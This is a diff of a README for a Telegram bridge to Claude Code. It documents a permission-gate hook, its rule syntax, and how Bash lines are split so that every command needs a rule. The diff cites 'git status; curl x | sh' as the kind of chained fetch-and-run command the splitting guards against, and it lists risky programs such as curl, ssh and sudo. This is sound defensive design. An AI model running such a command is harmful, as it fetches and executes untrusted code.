@@ -213,28 +213,29 @@ A `PreToolUse` hook on `*`. It allows a call that the union of `permissions.allo
 
 Rules stored by the gate before `ccrules` are in its old form, `Write(/abs/path)` and `Edit(/abs/path)`, which Claude Code reads otherwise (one slash is the project's, and a `Write(…)` rule is never read): they no longer allow, and as deny rules they never protected. `bin/migrate-rules <project>` lists what it would rewrite (`Edit(//abs/path)`, `Read(//abs/path)`); `--write` writes it, keeping the old file beside.
 
-Rule grammar, a superset of Claude Code's:
+Rules are written as in Claude Code's settings:
 
 ```
-Read                            # bare tool name = any invocation allowed
-Edit(/path/glob/**)             # fnmatch on tool_input.file_path
-Bash(cmd-glob)                  # fnmatch on EACH simple command of tool_input.command
-WebFetch(domain:example.com)    # exact host
-WebFetch(domain:*.example.com)  # subdomain wildcard
-Skill(skill-name)               # exact skill name
-Tool(key:value)                 # generic key:value equality on tool_input
+Read                            # the whole tool
+Edit(//path/dir/**)             # // from the root, ~/ from home, / from the project; gitignore globs (* stays within a name)
+Bash(git log *)                 # * is anything; checked on EACH simple command of tool_input.command
+WebFetch(domain:example.com)    # that host
+Skill(skill-name)
+mcp__server__tool
 ```
 
-**Bash is checked per simple command.** A glob on the raw string would let `Bash(git status *)` pass `git status; curl x | sh`, so the hook splits the command on unquoted `;` `&&` `||` `|` `&` and newlines, pulls out `$( )`, backticks, `<( )` `>( )` and the substitutions inside unquoted heredocs, and requires a rule for every piece:
+**Bash is checked per simple command.** A glob on the raw string would let `Bash(git status *)` pass `git status; curl x | sh`, so [`bashline.py`](bashline.py) reads the line: every command it runs, those in `$( )`, backticks, `<( )`, functions, loops and unquoted heredocs included, needs a rule, and so does every file it writes. It reads a subset of bash exactly; a line outside it (`coproc`, `let`, `$[ ]`, a heredoc delimiter partly in quotes…) is one it cannot follow, and the operator is asked.
 
 - `Bash(ls *)` also covers bare `ls`.
-- Loop and `if` keywords, pure assignments, `export`/`local`, and inert builtins (`true`, `read`, `[`, `test`, `exit`, `wait`…) need no rule: `for f in *; do file $f; done` needs only `file`.
-- `TZ=`, `LANG=`, `LC_*=`, `TERM=`, `COLUMNS=`, `NO_COLOR=` in front of a command are dropped before matching (`TZ=UTC date` is `date`). Any other `VAR=value` stays part of the text.
-- An output redirection is a write: `> path` needs a `Write(...)` or `Edit(...)` rule for the path (resolved against the session cwd), except `/dev/null` and the std streams. A rule that spells the redirection out (`Bash(printf * > /path/out.txt)`) also covers it.
+- What only moves things around in the line's own shell needs no rule: `if`, loops, `[ ]`, `[[ ]]`, `(( ))`, `read`, `set -e`, `exit`, variables, `local`. So `for f in *; do file "$f"; done` needs only `file`.
+- It does need one when programs or the shell see it: `export X=…`, and an assignment to a name that is already in the environment, or that the shell itself reads (`PATH=…`). `TZ`, `LANG`, `LC_*`, `TERM`, `COLUMNS` and `NO_COLOR` are free.
+- bash runs the `$( )` it finds in the *value* of what it takes for a number or a variable's name (`$((x))`, `[[ $x -eq 0 ]]`, `test -v "$x"`). A value the line does not say, a command's output for instance, is one it cannot follow there; `$(wc -l < f)`, `$(date +%s)` and the like are numbers.
+- `VAR=value` in front of a command stays part of the text, but for the free names above (`TZ=UTC date` is `date`).
+- `timeout`, `nice`, `nohup`, `stdbuf`, `command` and `builtin` in front of a command are looked through, as Claude Code does: a rule for what they run is enough.
+- An output redirection is a write: `> path` needs an `Edit(…)` rule for the path, except `/dev/null` and the std streams. After a `cd` a relative path needs one in both directories, since the `cd` may fail. A rule that spells the redirection out (`Bash(printf * > /path/out.txt)`) also covers it.
 - An exact rule equal to the whole command string passes as is.
-- A command the lexer cannot follow (unbalanced quotes or parens) matches nothing: the operator is asked.
 
-The rule ✅ always stores is the narrowest for each missing piece: program and subcommand plus `*` (`git log *`), the script for an interpreter (`python3 script.py *`, `python3 -m module`), and the exact command for `-c` code, for an option before the subcommand (`git -C dir log`), and for programs where a `*` is a blank cheque (`rm`, `mv`, `cp`, `curl`, `ssh`, `kill`, `find`, `sed`, `awk`, `systemctl`, `docker`, `sudo`…). A write by redirection gets `Write(<absolute path>)`. Globs on paths are still fnmatch: `*` crosses spaces and slashes. A rule narrows what the agent does by accident; it is not a sandbox.
+The rule ✅ always stores is the narrowest for each missing piece: program and subcommand plus `*` (`git log *`), the script for an interpreter (`python3 script.py *`, `python3 -m module`), and the exact command for `-c` code, for an option before the subcommand (`git -C dir log`), and for programs where a `*` is a blank cheque (`rm`, `mv`, `cp`, `curl`, `ssh`, `kill`, `find`, `sed`, `awk`, `systemctl`, `docker`, `sudo`…). A write by redirection gets `Edit(/<absolute path>)`. A rule narrows what the agent does by accident; it is not a sandbox.
 
 **Bootstrap trap.** Approvals arrive as Telegram events, which reach the agent only once its watch runs. The tool calls the `start` skill makes before that (Bash, Skill, Monitor, ToolSearch, the Task tools) must therefore be allowed without asking, or the first run waits for an answer it cannot hear. The settings template allow-lists them by bare name; tighten after the session is up, once you have seen the traffic. Keep `WebFetch` / `WebSearch` off the bare-name list so network reach stays gated.
 
@@ -289,7 +290,7 @@ To try the bridge in the foreground: `CLAUDE_TGBOT_CONSUMER_DIR=/path/to/consume
 
 - `bot.py`, `usage.py`, `strings.py` — the bridge, the usage report, every user-facing text (en, it).
 - `bin/tg-send` — every outbound send. `bin/*.sh` — installer helpers.
-- `hooks/` — `gate-permission.py`, `permission.py`, `turn.py`.
+- `hooks/` — `gate-permission.py`, `permission.py`, `turn.py`; `ccrules.py` (how a permission rule matches) and `bashline.py` (what a command line runs) for them.
 - `commands/` — `/tgbot-install`, `/tgbot-update`, `/tgbot-uninstall`.
 - `skills/start`, `skills/close` — the session's bring-up and close rituals. The installer copies them into the consumer's `.claude/skills/`, where they are the consumer's to adapt; the copy in the consumer is the one its sessions run.
 - `rc-templates/` — systemd and rc.d templates, the consumer `settings.json`.
